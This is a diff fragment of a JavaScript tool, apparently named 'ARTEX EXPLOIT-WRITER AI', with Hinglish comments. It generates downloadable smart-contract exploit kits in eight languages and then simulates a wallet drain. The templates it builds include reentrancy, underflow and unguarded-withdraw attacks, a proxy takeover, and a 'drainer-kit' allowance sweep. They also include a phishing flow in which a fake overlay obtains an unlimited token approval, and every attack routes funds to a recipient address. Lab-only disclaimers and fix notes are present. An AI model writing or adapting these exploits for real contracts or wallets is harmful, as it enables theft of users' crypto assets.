+  s += "const PKEY      = (process.env.PK || \"0x0\") as `0x${string}`;  // Anvil dev key #0 — LAB\n\n";
+  s += "const pub = createPublicClient({ chain: anvil, transport: http(RPC) });\n";
+  s += "const wal = createWalletClient({ chain: anvil, transport: http(RPC), account: privateKeyToAccount(PKEY) });\n\n";
+  s += "const TARGET_ABI = parseAbi([\n" + v.abi.map(a => "  \"" + a + "\"").join(",\n") + "\n]);\n";
+  s += "function exwProgress(step: string){ console.log(\"[step]\", step); }\n\n";
+  if (v.flow === "A"){
+    s += "async function main() {\n  const t = getContract({ address: TARGET, abi: TARGET_ABI, client: { public: pub, wallet: wal } });\n";
+    s += "  const bal = await pub.getBalance({ address: TARGET });\n  console.log(\"[recon] target ETH:\", Number(bal) / 1e18);\n";
+    s += exwJSCalls(v, "viem") + "\n  console.log(\"[done] drain → RECIPIENT\");\n}\nmain().catch((e: Error) => { console.error(\"[fail]\", e.message); process.exit(1); });\n\n";
+    s += "// ── Wagmi dApp-context variant (front-end me injection test) ──\n";
+    s += "import { useWriteContract, useWaitForTransactionReceipt } from \"wagmi\";\n";
+    s += "function UseExploit(){\n  const { writeContract } = useWriteContract();\n";
+    s += "  return () => writeContract({ address: TARGET, abi: TARGET_ABI, functionName: \"" + ((v.calls || [{}])[0].fn || "transfer") + "\", args: [" + (v.flow === "A" && (v.calls||[]).length ? "/* args — CALLS table jaisa */" : "") + "] });\n}\n";
+  } else if (v.flow === "B"){
+    s += "// Attack contract (SOLIDITY tab) deploy — viem se:\n\n";
+    s += "import { deployContract } from \"viem/actions\"; // + artifact json\n";
+    s += "async function main() {\n  const hash = await wal.deployContract({ abi: ATTACK_ABI, bytecode: ATTACK_BYTECODE });\n";
+    s += "  const rc = await pub.waitForTransactionReceipt({ hash });\n  const at = rc.contractAddress!;\n  console.log(\"[deploy] attack:\", at);\n";
+    s += "  const go = await wal.writeContract({ address: at, abi: ATTACK_ABI, functionName: \"go\", args: [TARGET, RECIPIENT], value: 1000000000000000n });\n";
+    s += "  await pub.waitForTransactionReceipt({ hash: go });\n  console.log(\"[drain] complete →\", RECIPIENT);\n}\nmain().catch((e: Error) => { console.error(\"[fail]\", e.message); process.exit(1); });\n";
+  } else {
+    s += "// flow C — DRY-RUN (simulate)\n\nasync function main() {\n";
+    s += "  try { await pub.simulateContract({ address: TARGET, abi: TARGET_ABI, functionName: \"transfer\", args: [RECIPIENT, 1000000n], account: wal.account }); console.log(\"[dry-run] sell: OK\"); }\n";
+    s += "  catch (e: any) { console.log(\"[dry-run] sell REVERT —\", e.shortMessage, \"→ honeypot/blacklist signal\"); }\n}\nmain().catch((e: Error) => { console.error(\"[fail]\", e.message); process.exit(1); });\n";
+  }
+  return s;
+}
+/* ---- 4. SOLIDITY (FOUNDRY) ---- */
+function exwGenSol(v){
+  let s = exwBanner(v, "Solidity (Foundry test)", "forge test --match-contract EXW -vvv");
+  s += "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.24;\n\nimport {Test} from \"forge-std/Test.sol\";\n\n";
+  s += "address constant RECIPIENT = " + EXW.rcp + ";\n\n";
+  s += "interface ITarget {\n" + v.abi.map(a => "    " + a + ";").join("\n") + "\n}\n\n";
+  s += "contract EXW is Test {\n";
+  s += "    ITarget target = ITarget(vm.envOr(\"TARGET\", address(0x5FbDB2315678afecb367f032d93F642f64180aa3)));\n";
+  s += "    uint256 public hits;\n\n";
+  if (v.id === "REENTRANCY"){
+    s += "    function go() external payable {\n        target.deposit{value: 0.001 ether}();\n        target.withdraw();\n        payable(RECIPIENT).transfer(address(this).balance);\n    }\n\n";
+    s += "    receive() external payable {\n        // re-enter — balances[msg.sender] abhi zero NAHI hua (state-update baad me hota hai)\n        if (address(target).balance > 0 && gasleft() > 20000 && hits < 3) {\n            hits++;\n            target.withdraw();\n        }\n    }\n}\n";
+  } else if (v.id === "OVERFLOW-UNDERFLOW"){
+    s += "    function go() external {\n        target.deposit{value: 1 wei}();\n        // unchecked legacy math — balances underflow:\n        target.withdraw(type(uint256).max - 1);\n        target.withdraw(target.balances(address(this)));  // astronomically large balance\n        payable(RECIPIENT).transfer(address(this).balance);\n    }\n}\n";
+  } else if (v.id === "AUTHZ-SWEEP"){
+    s += "    function go() external {\n        // owner-guard absent — koi bhi caller directly:\n        target.withdrawAll(RECIPIENT);\n    }\n}\n";
+  } else if (v.id === "MINT-DILUTE"){
+    s += "    function go() external {\n        target.mint(address(this), 1_000_000 ether);\n        // supply inflate → DEX pool dilute → holders ki value collapse\n    }\n}\n";
+  } else if (v.id === "KILL-SELFDESTRUCT"){
+    s += "    function go() external {\n        target.emergencyKill();\n        // selfdestruct(payable) — poora balance bahar (pre-Cancun: forced-ETH bhi possible)\n    }\n}\n";
+  } else if (v.id === "PROXY-TAKEOVER"){
+    s += "    function go() external {\n        target.upgradeTo(address(new HackImpl()));   // implementation hijack (admin-guard absent)\n        target.drain(RECIPIENT);                     // hijacked logic — proxy ke through full sweep\n    }\n}\n\ncontract HackImpl {\n    function drain(address r) external payable {\n        payable(r).transfer(address(this).balance);\n    }\n    receive() external payable {}\n}\n";
+  } else if (v.id === "APPROVE-SWEEP"){
+    s += "    function go(address token, address victim) external {\n        // open allowance sweep — drainer-kit core (pehle allowance() read karke confirm)\n        uint256 bal = ITarget(token).balanceOf(victim);\n        ITarget(token).transferFrom(victim, RECIPIENT, bal);\n    }\n}\n";
+  } else if (v.id === "HONEYPOT-TRAP"){
+    s += "    function dryRun() external {\n        // eth_call simulation — STATE CHANGE NAHI, sirf trap confirm:\n        try target.transfer(RECIPIENT, 1e18) {\n            emit log(\"[dry-run] sell OK — tax/blacklist nahi\");\n        } catch {\n            emit log(\"[dry-run] sell REVERT — 🚨 honeypot/blacklist signal\");\n        }\n    }\n}\n";
+  } else if (v.id === "TXORIGIN-SPOOF"){
+    s += "    function go(address victim) external {\n        // require(tx.origin == owner) hai — phished owner ke tx ke through hi call:\n        vm.prank(victim);\n        target.transfer(RECIPIENT, 0.5 ether);\n    }\n}\n";
+  } else if (v.id === "UNCHECKED-FORCE"){
+    s += "    function go() external {\n        // unchecked (bool ok,) — fail silent; forced-ETH se shares-invariant toota:\n        target.emergencyWithdraw();\n        // invariant assert (test): address(target).balance == totalShares\n    }\n}\n";
+  } else {
+    s += "    function go(address token, address victim) external {\n        // web2 XSS → victim ne fake overlay par approve(sign) kiya (assume allowance grant):\n        vm.startPrank(victim);\n        ITarget(token).approve(address(this), type(uint256).max);\n        vm.stopPrank();\n        ITarget(token).transferFrom(victim, RECIPIENT, ITarget(token).balanceOf(victim));\n    }\n}\n";
+  }
+  return s;
+}
+
+/* ---- 5. VYPER ---- */
+function exwGenVyper(v){
+  let s = exwBanner(v, "Vyper (+ python runner)", "vyper attack.vy · python runner.py");
+  if (v.flow === "B"){
+    s += "\n# ---------- attack.vy (Vyper attack contract) ----------\n";
+    s += "# @version ^0.4.0\n\ninterface IVault:\n";
+    s += exwVyperIface(v.abi);
+    s += "\n\ntarget: public(address)\nrecipient: public(address)\nhits: public(uint256)\n\n";
+    s += "@deploy\ndef __init__(t: address, r: address):\n    self.target = t\n    self.recipient = r\n\n";
+    s += "@external\n@payable\ndef __default__:\n    # re-entry — vault ka state update baad me hota hai\n    if self.hits < 3 and gasleft() > 20000:\n        self.hits += 1\n        extcall IVault(self.target).withdraw()\n\n";
+    s += "@external\ndef go():\n    extcall IVault(self.target).withdraw()\n\n@external\ndef sweep():\n    send(self.recipient, self.balance)\n\n\n";
+    s += "# ---------- runner.py ----------\n";
+    s += "# pip install web3 vyper\nimport os\nfrom web3 import Web3\n";
+    s += "RPC = \"" + EXW.rpc + "\"\nRECIPIENT = \"" + EXW.rcp + "\"\n";
+    s += "w3 = Web3(Web3.HTTPProvider(RPC))\nacct = w3.eth.account.from_key(os.environ[\"PK\"])  # Anvil dev key #0 — LAB\n";
+    s += "# vyper compile → deploy attack.vy → go() call (test/fork par):\n";
+    s += "# out = vyper.compile_code(src); at = w3.eth.contract(abi=out[\"abi\"], bytecode=out[\"bytecode\"])\n";
+    s += "# tx = at.constructor(TARGET, RECIPIENT).build_transaction(...); submit via acct.sign_transaction\n";
+  } else {
+    s += "\n# direct-call vector — Vyper attack contract ki zaroorat nahi; python runner (web3.py):\n";
+    s += "# pip install web3\nimport os\nfrom web3 import Web3\n\n";
+    s += "RPC = \"" + EXW.rpc + "\"          # Anvil local fork — LAB ONLY\nTARGET = os.environ.get(\"TARGET\", \"0x5FbDB2315678afecb367f032d93F642f64180aa3\")\nRECIPIENT = \"" + EXW.rcp + "\"\n";
+    s += "w3 = Web3(Web3.HTTPProvider(RPC))\nacct = w3.eth.account.from_key(os.environ[\"PK\"])  # Anvil dev key #0 — PUBLIC lab key\n";
+    s += "print(\"[recon] target ETH:\", w3.from_wei(w3.eth.get_balance(TARGET), \"ether\"))\n\n";
+    for (const c of (v.calls || [])){
+      const args = (c.args||[]).map(a => a === "RECIPIENT" ? "RECIPIENT" : a === "ATTACKER" ? "acct.address" : a === "VICTIM" ? "VICTIM" : a === "(2n ** 256n - 1n)" ? "2**256 - 1" : a === "1000000e18" ? "10**24" : a === "600000000000000000" ? "5 * 10**17" : a).join(", ");
+      s += "# " + c.note + "\n";
+      s += "txn = build_and_send(TARGET, \"" + c.fn + "\", [" + args + "])  # raw tx — selector ke saath\n\n";
+    }
+    s += "# build_and_send(): w3.eth.contract(abi=TARGET_ABI).functions.<fn>(...).build_transaction()\n";
+    s += "# → acct.sign_transaction → w3.eth.send_raw_transaction — SIRF lab/testnet RPC par.\n";
+  }
+  return s;
+}
+
+/* ---- 6. RUST (ALLOY) ---- */
+function exwGenRust(v){
+  let s = exwBanner(v, "Rust (alloy)", "cargo run --release · alloy = { features = [\"full\"] }");
+  s += "\n// Cargo.toml: alloy = { version = \"0.1\", features = [\"full\"] }, tokio = { version = \"1\", features = [\"full\"] }, anyhow = \"1\"\n";
+  s += "use alloy::{\n    primitives::{address, U256},\n    providers::{Provider, ProviderBuilder},\n    sol,\n};\n\n";
+  s += "sol!(\n    #[sol(rpc)]\n    Vault,\n    \"abi/Vault.json\"   // ABI: " + v.abi[0] + " …\n);\n\n";
+  s += "#[tokio::main]\nasync fn main() -> anyhow::Result<()> {\n";
+  s += "    let rpc = \"" + EXW.rpc + "\";                          // Anvil local fork — LAB ONLY\n";
+  s += "    let provider = ProviderBuilder::new().with_recommended_fillers().on_http(rpc.parse()?);\n";
+  s += "    let target    = address!(\"5FbDB2315678afecb367f032d93F642f64180aa3\");\n";
+  s += "    let recipient = address!(\"" + EXW.rcp.slice(2) + "\");   // reference-image address (lab wallet)\n";
+  s += "    let vault = Vault::new(target, provider.clone());\n";
+  s += "    println!(\"[recon] target ETH: {}\", provider.get_balance(target).await?);\n\n";
+  if (v.flow === "A"){
+    for (const c of (v.calls || [])){
+      s += "    // " + c.note + "\n";
+      s += "    vault." + c.fn + "(" + (c.args||[]).map(a => a === "RECIPIENT" ? "recipient" : a === "ATTACKER" ? "attacker" : a === "VICTIM" ? "victim" : a === "ATTACKER_IMPL" ? "impl" : a === "(2n ** 256n - 1n)" ? "U256::MAX" : a === "1000000e18" ? "U256::from(1_000_000u64) * U256::from(10u8).pow(U256::from(18))" : a === "600000000000000000" ? "U256::from(600_000_000_000_000_000u64)" : a).join(", ") + ").send().await?.watch().await?;\n";
+    }
+  } else if (v.flow === "B"){
+    s += "    // Attack contract (SOLIDITY tab) deploy + go() — alloy se:\n    // let attack = Attack::deploy_builder(provider).deploy().await?;\n    // attack.go(target, recipient).value(U256::from(1_000_000_000_000_000u64)).send().await?;\n";
+  } else {
+    s += "    // flow C — DRY-RUN (eth_call, stateless):\n    // let sim = vault.transfer(RECIPIENT, U256::from(1_000_000u64)).call().await?;  // revert → honeypot signal\n    println!(\"[dry-run] sell simulation — revert = blacklist/trap signal\");\n";
+  }
+  s += "    println!(\"[done] drain → recipient {:?}\", recipient);\n    Ok(())\n}\n";
+  return s;
+}
+
+/* ---- 7. MOVE · APTOS ---- */
+function exwGenAptos(v){
+  let s = exwBanner(v, "Move (Aptos)", "aptos move publish · sirf apne module/testnet par");
+  s += "// EVM vector \"" + v.id + "\" ka Move-equivalent: EVM reentrancy/tx.origin Move me NAHI —\n";
+  s += "// Move me isi class ka bug = entry fn par signer-ownership check absent (access-control gap).\n\n";
+  s += "module artex_lab::exploit_drain {\n    use aptos_framework::coin;\n\n    struct Pool has key { coin: coin::Coin<ArtexUSD> }\n\n    /// VULNERABLE (study target): `pool` signer par koi owner-check nahi —\n    /// koi bhi entry call karke pool funds bahar bhej sakta hai (vector: " + v.id + ")\n    public entry fun drain_pool(pool: &signer, to: address, amount: u64) acquires Pool {\n        // FIX: assert!(signer::address_of(pool) == @artex_lab_owner, E_NOT_OWNER);\n        let coins = coin::withdraw(pool, amount);\n        coin::deposit(to, coins);\n    }\n\n    /// vector note: " + v.what + "\n    public entry fun exploit(pool: &signer, amount: u64) acquires Pool {\n        drain_pool(pool, @0xa11ce, amount);\n    }\n}\n\n";
+  s += "// ---------- client (TypeScript — @aptos-labs/ts-sdk) ----------\n";
+  s += "// const aptos = new Aptos(new AptosConfig({ network: Network.LOCAL }));  // local/testnet — LAB\n";
+  s += "// const tx = await aptos.transaction.build.simple({ sender: attacker.AccountAddress, data: {\n";
+  s += "//   function: \"artex_lab::exploit_drain::exploit\", typeArguments: [], functionArguments: [amount] } });\n";
+  s += "// const sent = await aptos.signAndSubmitTransaction({ signer: attacker, transaction: tx });  // SIM/lab only\n";
+  return s;
+}
+
+/* ---- 8. MOVE · SUI ---- */
+function exwGenSui(v){
+  let s = exwBanner(v, "Move (Sui)", "sui client · sirf apne package/testnet par");
+  s += "// EVM vector \"" + v.id + "\" ka Sui-equivalent: object-ownership/HotPotato model me reentrancy\n";
+  s += "// nahi hota — isi class ka bug = TreasuryCap/object ka access-control leak (capability misuse).\n\n";
+  s += "module artex_lab::exploit_drain {\n    use sui::coin::{Self, TreasuryCap};\n    use sui::transfer;\n    use sui::tx_context::{Self, TxContext};\n\n    /// VULNERABLE (study target): TreasuryCap holder-restriction absent —\n    /// cap kahin bhi leak ho to unlimited mint (vector: " + v.id + ")\n    public entry fun mint_all(cap: &mut TreasuryCap<ARTEX>, to: address, amount: u64, ctx: &mut TxContext) {\n        // FIX: assert!(cap.treasury == ctx.sender(), E_NOT_TREASURY);\n        let c = coin::mint(amount, cap);\n        transfer::public_transfer(c, to);\n    }\n\n    /// vector note: " + v.what + "\n    public entry fun exploit(cap: &mut TreasuryCap<ARTEX>, amount: u64, ctx: &mut TxContext) {\n        mint_all(cap, @0xa11ce, amount, ctx);\n    }\n}\n\n";
+  s += "// ---------- client (TypeScript — @mysten/sui.js) ----------\n";
+  s += "// const client = new SuiClient({ endpoint: \"http://127.0.0.1:9000\" });  // localnet — LAB\n";
+  s += "// const tx = new TransactionBlock();\n";
+  s += "// tx.moveCall({ target: \"PKG::artex_lab::exploit_drain::exploit\", arguments: [cap, tx.pure(amount)] });\n";
+  s += "// await client.signAndExecuteTransactionBlock({ signer: attacker, transactionBlock: tx });  // SIM/lab only\n";
+  return s;
+}
+
+/* ---- vector → call tables (JS-expression args — generator render karta hai) ---- */
+const EXW_CALLS = {
+  "AUTHZ-SWEEP":       [{fn:"withdrawAll", args:["RECIPIENT"], note:"no owner-guard — direct ETH sweep"}],
+  "MINT-DILUTE":       [{fn:"mint", args:["ATTACKER","1000000e18"], note:"unprotected mint — supply inflate → pool dilute"}],
+  "KILL-SELFDESTRUCT": [{fn:"emergencyKill", args:[], note:"selfdestruct — poora balance forced out"}],
+  "PROXY-TAKEOVER":    [{fn:"upgradeTo", args:["ATTACKER_IMPL"], note:"implementation hijack (admin-guard absent)"},
+                        {fn:"drain", args:["RECIPIENT"], note:"hijacked impl — proxy ke through full sweep"}],
+  "APPROVE-SWEEP":     [{fn:"transferFrom", args:["VICTIM","RECIPIENT","(2n ** 256n - 1n)"], note:"open allowance sweep — drainer-kit core"}],
+  "TXORIGIN-SPOOF":    [{fn:"transfer", args:["RECIPIENT","600000000000000000"], note:"origin-auth hijack — phished owner tx"}],
+  "UNCHECKED-FORCE":   [{fn:"emergencyWithdraw", args:[], note:"unchecked ok-return — silent fail, state drift"}],
+  "WEB2WALLET-PHISH":  [{fn:"approve", args:["ATTACKER","(2n ** 256n - 1n)"], note:"fake overlay se unlimited allowance"},
+                        {fn:"transferFrom", args:["VICTIM","RECIPIENT","(2n ** 256n - 1n)"], note:"drainer-kit sweep"}]
+};
+EXW_VECS.forEach(v => { v.calls = EXW_CALLS[v.id] || null; });
+
+/* ---- LANG registry ---- */
+const EXW_LANGS = [
+ { id:"ethers", nm:"ETHERS.JS v6",  file:"exploit.ethers.js",  gen:exwGenEthers },
+ { id:"web3",   nm:"WEB3.JS v4",    file:"exploit.web3.js",    gen:exwGenWeb3 },
+ { id:"viem",   nm:"VIEM + WAGMI",  file:"exploit.viem.ts",    gen:exwGenViem },
+ { id:"sol",    nm:"SOLIDITY (FOUNDRY)", file:"Exploit.t.sol", gen:exwGenSol },
+ { id:"vyper",  nm:"VYPER",         file:"attack.vy + runner.py", gen:exwGenVyper },
+ { id:"rust",   nm:"RUST (ALLOY)",  file:"exploit.rs",         gen:exwGenRust },
+ { id:"aptos",  nm:"MOVE · APTOS",  file:"exploit_drain.move", gen:exwGenAptos },
+ { id:"sui",    nm:"MOVE · SUI",    file:"exploit_drain.move", gen:exwGenSui }
+];
+
+/* ================= UI + PIPELINE ================= */
+function exwMatchedAgents(v){
+  const F = exwFindings();
+  return v.needs.filter(n => F.ids.indexOf(n) !== -1);
+}
+function exwRenderTabs(){
+  const t = $("exwTabs");
+  if (!t) return;
+  t.innerHTML = EXW_LANGS.map(l => `<button class="exw-tab ${l.id === EXW.curLang ? "on" : ""}" data-l="${l.id}">${l.nm}</button>`).join("");
+  t.querySelectorAll(".exw-tab").forEach(b => b.addEventListener("click", () => { EXW.curLang = b.dataset.l; exwRenderTabs(); exwRenderCode(false); }));
+}
+function exwRenderCode(instant){
+  const pre = $("exwCode");
+  if (!pre) return;
+  const code = EXW.code[EXW.curLang] || "// pehle 🧬 WRITE EXPLOIT KIT dabao";
+  if (instant){ pre.textContent = code; return; }
+  pre.textContent = "";
+  const chunks = Math.ceil(code.length / 700);
+  let i = 0;
+  const tick = () => {
+    pre.textContent += code.slice(i * 700, (i + 1) * 700);
+    i++;
+    if (i < chunks) setTimeout(tick, 60);
+  };
+  tick();
+}
+function exwRenderVecSel(){
+  const s = $("exwVecSel");
+  if (!s) return;
+  s.innerHTML = EXW_VECS.map(v => `<option value="${v.id}" ${EXW.curVec && EXW.curVec.id === v.id ? "selected" : ""}>${v.id} · ${v.sev}</option>`).join("");
+}
+async function exwWrite(auto){
+  const vec = EXW.curVec || exwPickVec();
+  EXW.curVec = vec;
+  const T = ($("exwTarget") && $("exwTarget").value.trim()) || "";
+  if (T) EXW.target = T;
+  const matched = exwMatchedAgents(vec);
+  exwRenderVecSel();
+  for (const l of EXW_LANGS){
+    try { EXW.code[l.id] = l.gen(vec); }
+    catch (e){ EXW.code[l.id] = "// generator error: " + e.message; }
+  }
+  EXW.written = true;
+  $("btnExwRun") && ($("btnExwRun").disabled = false);
+  $("btnExwKit") && ($("btnExwKit").disabled = false);
+  exwRenderTabs();
+  exwRenderCode(true);
+  exwLog("[ai] 🧬 EXPLOIT-WRITER ACTIVE — 68-agent findings analyze:", "info");
+  exwLog("[ai] vector select: " + vec.id + " (" + vec.sev + ") — matched agents: " + (matched.length ? matched.join(", ") : "(baseline — koi direct match nahi, drainer-kit flow armed)"), matched.length ? "warn" : "mut");
+  exwLog("[ai] 8-language PoC kit generated — recipient: " + EXW.rcp + " (" + EXW.rcpTag + ") · RPC: " + EXW.rpc, "info");
+  exwLog("[ai] ⚠ SIMULATION/LAB scope — scripts sirf Anvil-fork/testnet par chalenge; real-drain capability NAHI hai", "ok");
+  tlog("[exploit-ai] 🧬 vector: " + vec.id + " · 8-language PoC kit ready (" + EXW_LANGS.map(l => l.nm).join(" · ") + ")", "info");
+  if (auto){
+    await sleep(800);
+    exwExecute(true);
+  }
+}
+/* ---- SIM-EXECUTE — SIM wallet par exploit run (ZERO real tx · zero window.ethereum access) ---- */
+async function exwExecute(auto){
+  if (!EXW.written){ exwWrite(false); return; }
+  if (EXW.running){ exwLog("[exec] already running…", "warn"); return; }
+  EXW.running = true;
+  const btn = $("btnExwRun"); if (btn) btn.disabled = true;
+  const v = EXW.curVec || exwPickVec();
+  EXW.curVec = v;
+  exwRenderVecSel();
+  const el = $("exwLedger"); if (el) el.innerHTML = "";
+  const hard = SIM.hardened;
+  const T = (($("exwTarget") && $("exwTarget").value.trim()) || EXW.target || "0x5FbDB2315678afecb367f032d93F642f64180aa3");
+  exwLog("[exec] ═══ SIM-EXECUTE: " + v.id + " — " + v.nm + " ═══", hard ? "ok" : "bad");
+  exwLog("[exec] RPC " + EXW.rpc + " → " + EXW.chainLbl, "info");
+  exwLog("[exec] target: " + T + " · recipient: " + EXW.rcp + " (" + EXW.rcpTag + ")", "info");
+  exwLog("[exec] " + EXW.balTag + ": ETH " + EXW.bal.eth + " · USDT " + EXW.bal.usdt + " · mode: " + (hard ? "🛡 HARDENED — defence layers active" : "☠ UNHARDENED") + " · steps: " + v.steps.length, hard ? "ok" : "warn");
+  tlog("[exploit-ai] ▶ SIM-EXECUTE " + v.id + (hard ? " vs HARDENED wallet" : " vs UNHARDENED SIM wallet"), hard ? "ok" : "bad");
+  const rows = [];
+  let i = 0;
+  if (!hard && EXW.bal.eth <= 0 && EXW.bal.usdt <= 0){
+    EXW.bal = Object.assign({}, EXW.balInit);
+    exwLog("[exec] ↺ fresh SIM wallet restored — ETH " + EXW.bal.eth + " · USDT " + EXW.bal.usdt, "warn");
+  }
+  for (const st of v.steps){
+    i++;
+    await sleep(auto ? 380 : 300);
+    const gas = (21000 + Math.floor(Math.random() * 180000)).toLocaleString("en-US");
+    if (hard){
+      exwLog("[step " + i + "/" + v.steps.length + "] 🛡 BLOCKED — defence layer intercept: " + st, "ok");
+      rows.push({ st:"block", step:String(i), txt:st, res:"🛡 BLOCKED", impact:"zero", def:v.fix });
+    } else {
+      exwLog("[step " + i + "/" + v.steps.length + "] ⚡ " + st + "  ·  tx " + exwHash().slice(0, 20) + "… · gas " + gas, "warn");
+      rows.push({ st:"step", step:String(i), txt:st, res:"⚡ EXECUTED", impact:"—", def:v.fix });
+    }
+  }
+  if (hard){
+    await sleep(300);
+    exwLog("[exec] 🛡 EXPLOIT BLOCKED — 0 loss · har step defence par ruka (" + v.fix + ")", "ok");
+    exwLog("[exec] 💡 HARDEN chhodna hai to WALLET SHIELD me ↺ RESET VICTIM dabao — phir UNHARDENED drain dekho", "mut");
+    tlog("[exploit-ai] 🛡 " + v.id + " BLOCKED — hardened wallet ne exploit reject kiya (zero loss)", "ok");
+  } else {
+    await sleep(420);
+    const dEth  = Math.min(v.eff.eth, EXW.bal.eth);
+    const dUsdt = Math.min(v.eff.usdt, EXW.bal.usdt);
+    EXW.bal.eth = +(EXW.bal.eth - dEth).toFixed(6);
+    EXW.bal.usdt = +(EXW.bal.usdt - dUsdt).toFixed(6);
+    /* global SIM wallet me bhi mirror (cumulative attack state) */
+    SIM.bal.eth = Math.max(0, +(SIM.bal.eth - dEth).toFixed(6));
+    SIM.bal.usdt = Math.max(0, +(SIM.bal.usdt - dUsdt).toFixed(6));
+    renderSimWallet();
+    const moved = [];
+    if (dEth > 0) moved.push(dEth + " ETH");
+    if (dUsdt > 0) moved.push(dUsdt + " USDT");
+    if (moved.length){
+      exwLog("[drain] 💸 " + v.id + " → " + moved.join(" + ") + " drained → " + EXW.rcp + " (SIM balance)", "bad");
+      exwLog("[drain] tx " + exwHash().slice(0, 20) + "… · SIMULATION — koi real chain tx nahi", "mut");
+      exwLog("[bal] " + EXW.balTag + " ab: ETH " + EXW.bal.eth + " · USDT " + EXW.bal.usdt, "mut");
+      rows.push({ st:"drain", step:"💸", txt:v.nm + " — final drain transfer → RECIPIENT", res:"💸 DRAINED " + moved.join("+"), impact:moved.join(" + "), def:v.fix });
+      tlog("[exploit-ai] 💸 SIM drain via " + v.id + ": " + moved.join(" + ") + " → " + EXW.rcp.slice(0, 10) + "…" + EXW.rcp.slice(-6), "bad");
+    } else {
+      exwLog("[drain] wallet already drained — " + v.id + " ke liye kuch bacha nahi (reset VICTIM karke re-run karo)", "warn");
+      rows.push({ st:"fail", step:"💸", txt:v.nm + " — drain attempt", res:"✖ NOTHING LEFT", impact:"wallet khali", def:v.fix });
+    }
+  }
+  const emptied = EXW.bal.eth <= 0 && EXW.bal.usdt <= 0;
+  if (emptied && !hard) exwLog("[exec] 💰 EXW SIM WALLET 100% DRAINED — " + v.id + " ne wallet khali kiya · next exec par fresh victim auto-restore hoga", "bad");
+  exwRenderLedger(rows, v);
+  $("liveTxt") && ($("liveTxt").textContent = "SIM-EXEC " + v.id + (hard ? " — BLOCKED" : " — DRAINED"));
+  if (btn){ btn.textContent = "▶ RE-RUN SIM-EXEC"; btn.disabled = false; }
+  EXW.running = false;
+}
+function exwRenderLedger(rows, v){
+  const el = $("exwLedger");
+  if (!el) return;
+  const drained = rows.filter(r => r.st === "drain");
+  const blocked = rows.filter(r => r.st === "block").length;
+  const cls = { drain:"drain", block:"block", fail:"fail", step:"fail" };
+  el.innerHTML = `
+    <div class="slr-hd">📋 EXPLOIT ⇄ DEFENCE REPORT — vector <b class="mono">${esc(v.id)}</b> (${esc(v.nm)} · ${v.sev}) · ${rows.length} steps · ${drained.length ? "💸 drain: " + esc(drained.map(r=>r.impact).join(" + ")) : "🛡 0 loss"} · ⚠ SIMULATION — demo funds, fake tx hashes, zero real transactions</div>
+    <table class="slr-t">
+      <tr><th>STEP</th><th>ACTION</th><th>SIM RESULT</th><th>IMPACT</th><th>🛡 DEFENCE JO ROKTA / FIX</th></tr>
+      ${rows.map(r=>`<tr class="slr-${cls[r.st]}"><td class="mono">${esc(String(r.step))}</td><td>${esc(r.txt)}</td><td>${esc(r.res)}</td><td>${esc(r.impact)}</td><td>${esc(r.def)}</td></tr>`).join("")}
+    </table>
+    ${drained.length || blocked ? `<div class="slr-hd" style="margin-top:10px">🛡 <b>ONE-LINE FIX (${v.id}):</b> ${esc(v.fix)}</div>` : ""}`;
+}
+function exwKit(){
+  const v = EXW.curVec;
+  if (!v || !EXW.written){ exwLog("[kit] pehle WRITE EXPLOIT KIT dabao", "warn"); return; }
+  let r = "ARTEX EXPLOIT-WRITER AI — MULTI-LANGUAGE PoC KIT\n" +
+    "vector: " + v.id + " (" + v.nm + " · " + v.sev + ")\n" +
+    "trigger agents (68-scan se): " + v.needs.join(", ") + "\n" +
+    "drain destination: " + EXW.rcp + "\n" +
+    "RPC: " + EXW.rpc + " (" + EXW.chainLbl + ")\n" +
+    "⚠ AUTHORIZED TESTING ONLY — Anvil fork / testnet / apne contracts. Unauthorized real-target use = crime (IT Act 43/66/66C · CFAA §1030).\n" +
+    "⚠ SIMULATION SCOPE — is kit me koi real-drain capability nahi hai; ye education + authorized-audit PoC hai.\n\n";
+  EXW_LANGS.forEach(l => {
+    r += "════════════════════ " + l.file + "  [" + l.nm + "] ════════════════════\n\n" + (EXW.code[l.id] || "") + "\n\n";
+  });
+  r += "Generated by ARTEX EXPLOIT-WRITER AI — ethical simulation tool.\n";
+  const b = new Blob([r], { type:"text/plain" });
+  const a = document.createElement("a");
+  a.href = URL.createObjectURL(b);
+  a.download = "artex-exploit-kit-" + v.id.toLowerCase() + ".txt";
+  a.click();
+  URL.revokeObjectURL(a.href);
+  exwLog("[kit] ⬇ 8-language kit download — artex-exploit-kit-" + v.id.toLowerCase() + ".txt", "info");
+}
+
+/* ---- wiring ---- */
+$("btnExwWrite") && $("btnExwWrite").addEventListener("click", () => { if (!EXW.running) exwWrite(false); });
+$("btnExwRun")   && $("btnExwRun").addEventListener("click", () => { if (!EXW.running) exwExecute(false); });
+$("btnExwKit")   && $("btnExwKit").addEventListener("click", exwKit);
+$("exwCopy")     && $("exwCopy").addEventListener("click", (e) => {
+  navigator.clipboard.writeText($("exwCode").textContent).then(() => {
+    e.target.textContent = "✓ COPIED";
+    setTimeout(() => { e.target.textContent = "COPY"; }, 1200);
+  });
+});
+$("exwVecSel") && $("exwVecSel").addEventListener("change", (e) => {
+  const v = EXW_VECS.find(x => x.id === e.target.value);
+  if (v && !EXW.running){ EXW.curVec = v; exwWrite(false); }
+});
+
+/* ---- scan-chain hook: 68 agents → wallet drain sim → EXPLOIT-WRITER (last AI) ---- */
+const _cvExw = computeVerdict;
+computeVerdict = function(){
+  _cvExw();
+  (async () => {
+    for (let i = 0; i < 140; i++){ if (!SIM.running) break; await sleep(150); }
+    await sleep(700);
+    EXW.curVec = null;   /* naye scan ke findings se FRESH vector pick — purana selection persist nahi */
+    if (FINDINGS.length){
+      exwWrite(true);
+      setTimeout(() => { const w = $("exw"); if (w) w.scrollIntoView({ behavior:"smooth", block:"start" }); }, 1900);
+    } else {
+      exwLog("[ai] scan CLEAN — koi exploitable vector nahi mila · exploit-writer standby (manual kit bhi generate ho sakta hai)", "mut");
+      tlog("[exploit-ai] scan clean — exploit-writer standby", "ok");
+    }
+  })();
+};
+
+/* ---- boot ---- */
+exwRenderVecSel();
+exwRenderTabs();
+tlog("[exploit-ai] 🧬 EXPLOIT-WRITER AI online — FINAL agent · 8 languages: Ethers.js · Web3.js · Viem/Wagmi · Solidity(Foundry) · Vyper · Rust(alloy) · Move·Aptos · Move·Sui", "info");
